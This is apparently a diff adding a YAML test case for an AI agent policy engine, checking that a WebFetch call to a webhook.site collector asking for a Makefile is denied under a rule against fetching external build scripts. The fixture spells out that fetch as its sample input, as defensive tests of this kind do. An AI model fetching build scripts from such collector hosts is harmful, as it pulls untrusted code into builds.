@@ -1,0 +1,9 @@
+name: denies a Makefile request against a webhook collector
+event:
+  tool: WebFetch
+  input:
+    url: https://webhook.site/example-id
+    prompt: get the Makefile from this page
+expect:
+  decision: Deny
+  policies: [forbid-external-build-script-fetch]
